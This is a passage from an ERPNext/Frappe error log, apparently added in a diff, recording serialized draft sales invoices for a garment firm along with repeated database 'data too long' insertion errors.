Selling","price_list_currency":"INR","plc_conversion_rate":1,"ignore_pricing_rule":0,"last_scanned_warehouse":null,"update_stock":0,"custom_total_payment_reference":0,"total_qty":577,"total_net_weight":0,"base_total":43900,"base_net_total":43900,"total":43900,"net_total":43900,"tax_category":"","base_total_taxes_and_charges":0,"total_taxes_and_charges":0,"base_grand_total":43900,"base_rounding_adjustment":0,"base_rounded_total":43900,"base_in_words":"","grand_total":43900,"rounding_adjustment":0,"use_company_roundoff_cost_center":0,"rounded_total":43900,"in_words":"","total_advance":0,"outstanding_amount":43900,"disable_rounded_total":0,"ignore_tax_withholding_threshold":0,"override_tax_withholding_entries":0,"custom_total_amount_with_outstanding_balance":"2847182","apply_discount_on":"Grand Total","base_discount_amount":0,"is_cash_or_non_trade_discount":0,"additional_discount_percentage":0,"discount_amount":0,"total_billing_hours":0,"total_billing_amount":0,"base_paid_amount":0,"paid_amount":0,"base_change_amount":0,"change_amount":0,"allocate_advances_automatically":0,"only_include_allocated_payments":0,"write_off_amount":0,"base_write_off_amount":0,"write_off_outstanding_amount_automatically":0,"redeem_loyalty_points":0,"loyalty_points":0,"loyalty_amount":0,"dont_create_loyalty_points":0,"ignore_default_payment_terms_template":0,"po_no":"","debit_to":"Debtors - BGN","party_account_currency":"INR","is_opening":"No","against_income_account":"Sales - BGN","amount_eligible_for_commission":43900,"commission_rate":0,"total_commission":0,"group_same_items":0,"language":"en","status":"Draft","is_internal_customer":0,"is_discounted":0,"doctype":"Sales Invoice","items":[{"name":"odctuahoj1","owner":"karthika@bggarments.in","creation":"2026-04-09 14:53:54.792165","modified":"2026-04-09 14:53:54.792165","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"has_item_scanned":0,"item_code":"CRAZY JUNIOR KIDS COTTON PRINT H/S TOP WITH AOP PRINTED SHORTS SET OM-234 O.NO-3134","custom_remarks":"SIZE 45,50,55,60,65,70 ","item_name":"CRAZY JUNIOR KIDS COTTON PRINT H/S TOP WITH AOP PRINTED SHORTS SET OM-234 O.NO-3134","description":"","item_group":"Products","image":"","qty":576,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":576,"price_list_rate":75,"base_price_list_rate":75,"margin_type":"","margin_rate_or_amount":0,"rate_with_margin":0,"discount_percentage":0,"discount_amount":0,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":75,"amount":43200,"base_rate":75,"base_amount":43200,"stock_uom_rate":75,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":75,"net_amount":43200,"base_net_rate":75,"base_net_amount":43200,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":0,"allow_zero_valuation_rate":0,"incoming_rate":82.41,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ROYAL AGENCY-GWALIOR-00099","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"},{"name":"odcopsr459","owner":"karthika@bggarments.in","creation":"2026-04-09 14:53:54.792165","modified":"2026-04-09 14:53:54.792165","modified_by":"karthika@bggarments.in","docstatus":0,"idx":2,"has_item_scanned":0,"item_code":"BUNDLE CHARGES","item_name":"BUNDLE CHARGES","description":"BUNDLE CHARGES","item_group":"Services","image":"","qty":1,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":1,"price_list_rate":750,"base_price_list_rate":750,"margin_type":"","margin_rate_or_amount":0,"rate_with_margin":0,"discount_percentage":6.67,"discount_amount":50,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":700,"amount":700,"base_rate":700,"base_amount":700,"stock_uom_rate":700,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":700,"net_amount":700,"base_net_rate":700,"base_net_amount":700,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":1,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"ROYAL AGENCY-GWALIOR-00099","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"}],"taxes":[],"tax_withholding_entries":[],"item_wise_tax_details":[],"pricing_rules":[],"packed_items":[],"timesheets":[],"payments":[],"advances":[],"payment_schedule":[{"name":"odeu6htv4c","owner":"karthika@bggarments.in","creation":"2026-04-09 14:53:55.089077","modified":"2026-04-09 14:53:55.089077","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"due_date":"2026-04-09","invoice_portion":100,"credit_days":0,"credit_months":0,"discount":0,"discount_validity":0,"payment_amount":43900,"outstanding":43900,"paid_amount":0,"discounted_amount":0,"base_payment_amount":43900,"base_outstanding":43900,"base_paid_amount":0,"parent":"ROYAL AGENCY-GWALIOR-00099","parentfield":"payment_schedule","parenttype":"Sales Invoice","doctype":"Payment Schedule"}],"sales_team":[],"custom_payment_reference":[],"__onload":{"make_payment_via_journal_entry":0,"apply_tds":null},"__last_sync_on":"2026-04-10T07:31:40.895Z","__unsaved":1}', 'action': 'Save', 'cmd': 'frappe.desk.form.save.savedocs'}
+2026-04-10 07:32:01,617 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 07:32:01,623 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 07:32:01,629 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 07:32:01,633 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 07:32:01,638 ERROR frappe Error while inserting deferred Error Log record: (1406, "Data too long for column 'method' at row 1")
+Site: newbgnon
+Form Dict: {}
+2026-04-10 10:15:56,108 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doc': '{"name":"SANGAM HOSIERY-00038","owner":"karthika@bggarments.in","creation":"2026-04-09 18:22:15.235154","modified":"2026-04-09 18:24:39.670939","modified_by":"karthika@bggarments.in","docstatus":0,"idx":0,"naming_series":"SANGAM HOSIERY-.#####","custom_change_invoice_no":0,"custom_new_invoice_no":"00001","customer":"SANGAM HOSIERY","custom_alternative_customer_name":"SANGAM ","custom_brand":"CRAZY","customer_name":"SANGAM HOSIERY","company":"BG GARMENTS NON","custom_lr_reference_no":"06.04.2026-NSFS-63519*1","custom_location":"RAIPUR","posting_date":"2026-04-10","posting_time":"18:24:39.688565","set_posting_time":0,"due_date":"2026-04-09","custom_customer_outstanding_balance":"₹ 5,28,760.00","custom_customer_base_outstanding":528760,"custom_previous_bill_no":"SANGAM HOSIERY-00035","is_pos":0,"is_consolidated":0,"is_return":0,"update_outstanding_for_self":1,"update_billed_amount_in_sales_order":0,"update_billed_amount_in_delivery_note":1,"is_debit_note":0,"apply_tds":0,"is_created_using_pos":0,"has_subcontracted":0,"custom_is_payment_invoice":0,"custom_customer_outstanding_amount":"323320","custom_paid_outstanding_amount":"323320","custom_paid_old_balance_amount":0,"currency":"INR","conversion_rate":1,"selling_price_list":"Standard Selling","price_list_currency":"INR","plc_conversion_rate":1,"ignore_pricing_rule":0,"last_scanned_warehouse":null,"update_stock":0,"custom_total_payment_reference":0,"total_qty":1521,"total_net_weight":0,"base_total":82880,"base_net_total":82880,"total":82880,"net_total":82880,"tax_category":"","base_total_taxes_and_charges":0,"total_taxes_and_charges":0,"base_grand_total":82880,"base_rounding_adjustment":0,"base_rounded_total":82880,"base_in_words":"","grand_total":82880,"rounding_adjustment":0,"use_company_roundoff_cost_center":0,"rounded_total":82880,"in_words":"","total_advance":0,"outstanding_amount":82880,"disable_rounded_total":0,"ignore_tax_withholding_threshold":0,"override_tax_withholding_entries":0,"custom_total_amount_with_outstanding_balance":"406200","apply_discount_on":"Grand Total","base_discount_amount":0,"is_cash_or_non_trade_discount":0,"additional_discount_percentage":0,"discount_amount":0,"total_billing_hours":0,"total_billing_amount":0,"base_paid_amount":0,"paid_amount":0,"base_change_amount":0,"change_amount":0,"allocate_advances_automatically":0,"only_include_allocated_payments":0,"write_off_amount":0,"base_write_off_amount":0,"write_off_outstanding_amount_automatically":0,"redeem_loyalty_points":0,"loyalty_points":0,"loyalty_amount":0,"dont_create_loyalty_points":0,"ignore_default_payment_terms_template":0,"po_no":"","debit_to":"Debtors - BGN","party_account_currency":"INR","is_opening":"No","against_income_account":"Sales - BGN","amount_eligible_for_commission":82880,"commission_rate":0,"total_commission":0,"group_same_items":0,"language":"en","status":"Draft","is_internal_customer":0,"is_discounted":0,"doctype":"Sales Invoice","items":[{"name":"ifom205am0","owner":"karthika@bggarments.in","creation":"2026-04-09 18:22:15.235154","modified":"2026-04-09 18:24:39.670939","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"has_item_scanned":0,"item_code":"CRAZY COTTON GUTTA EMB SHORTS BG-10016 O.NO-475","custom_remarks":"SIZE S,M,L,XL","item_name":"CRAZY COTTON GUTTA EMB SHORTS BG-10016 O.NO-475","description":"","item_group":"Products","image":"","qty":1520,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":1520,"price_list_rate":52,"base_price_list_rate":52,"margin_type":"Amount","margin_rate_or_amount":2,"rate_with_margin":0,"discount_percentage":0,"discount_amount":-2,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":54,"amount":82080,"base_rate":54,"base_amount":82080,"stock_uom_rate":54,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":54,"net_amount":82080,"base_net_rate":54,"base_net_amount":82080,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":0,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"SANGAM HOSIERY-00038","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"},{"name":"ifok8lut9n","owner":"karthika@bggarments.in","creation":"2026-04-09 18:22:15.235154","modified":"2026-04-09 18:24:39.670939","modified_by":"karthika@bggarments.in","docstatus":0,"idx":2,"has_item_scanned":0,"item_code":"BUNDLE CHARGES","item_name":"BUNDLE CHARGES","description":"BUNDLE CHARGES","item_group":"Services","image":"","qty":1,"stock_uom":"Nos","uom":"Nos","conversion_factor":1,"stock_qty":1,"price_list_rate":750,"base_price_list_rate":750,"margin_type":"Amount","margin_rate_or_amount":50,"rate_with_margin":0,"discount_percentage":0,"discount_amount":-50,"distributed_discount_amount":0,"base_rate_with_margin":0,"rate":800,"amount":800,"base_rate":800,"base_amount":800,"stock_uom_rate":800,"is_free_item":0,"apply_tds":1,"grant_commission":1,"net_rate":800,"net_amount":800,"base_net_rate":800,"base_net_amount":800,"delivered_by_supplier":0,"income_account":"Sales - BGN","is_fixed_asset":0,"expense_account":"Cost of Goods Sold - BGN","enable_deferred_revenue":0,"weight_per_unit":0,"total_weight":0,"warehouse":"Stores - BGN","use_serial_batch_fields":1,"allow_zero_valuation_rate":0,"incoming_rate":0,"item_tax_rate":"{}","actual_batch_qty":0,"actual_qty":0,"company_total_stock":0,"delivered_qty":0,"cost_center":"Main - BGN","page_break":0,"parent":"SANGAM HOSIERY-00038","parentfield":"items","parenttype":"Sales Invoice","doctype":"Sales Invoice Item"}],"taxes":[],"tax_withholding_entries":[],"item_wise_tax_details":[],"pricing_rules":[],"packed_items":[],"timesheets":[],"payments":[],"advances":[],"payment_schedule":[{"name":"ifpjgkmacd","owner":"karthika@bggarments.in","creation":"2026-04-09 18:22:15.366653","modified":"2026-04-09 18:24:39.670939","modified_by":"karthika@bggarments.in","docstatus":0,"idx":1,"due_date":"2026-04-09","invoice_portion":100,"credit_days":0,"credit_months":0,"discount":0,"discount_validity":0,"payment_amount":82880,"outstanding":82880,"paid_amount":0,"discounted_amount":0,"base_payment_amount":82880,"base_outstanding":82880,"base_paid_amount":0,"parent":"SANGAM HOSIERY-00038","parentfield":"payment_schedule","parenttype":"Sales Invoice","doctype":"Payment Schedule"}],"sales_team":[],"custom_payment_reference":[],"__onload":{"make_payment_via_journal_entry":0,"apply_tds":null},"__last_sync_on":"2026-04-10T10:15:50.164Z","__unsaved":1}', 'action': 'Save', 'cmd': 'frappe.desk.form.save.savedocs'}
+2026-04-10 11:30:42,425 ERROR frappe New Exception collected in error log
+Site: newbgnon
+Form Dict: {'doctype': 'Sales Invoice', 'docname': 'VINAY-00487', 'cmd': 'erpnext.accounts.doctype.unreconcile_payment.unreconcile_payment.doc_has_references'}
